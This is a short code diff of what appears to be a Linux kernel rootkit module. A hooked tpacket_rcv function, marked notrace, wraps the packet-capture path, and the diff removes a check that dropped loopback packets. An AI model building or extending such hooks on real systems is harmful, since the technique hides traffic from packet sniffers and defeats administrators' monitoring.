@@ -145,8 +145,6 @@ static notrace int hooked_tpacket_rcv(struct sk_buff *skb, struct net_device *de
     if (unlikely(!skb || !dev || !orig_tpacket_rcv))
         goto out;
     
-    if (dev->name[0] == 'l' && dev->name[1] == 'o')
-        return NET_RX_DROP;
     
     if (skb_is_nonlinear(skb)) {
         if (in_hardirq() || skb_shared(skb))
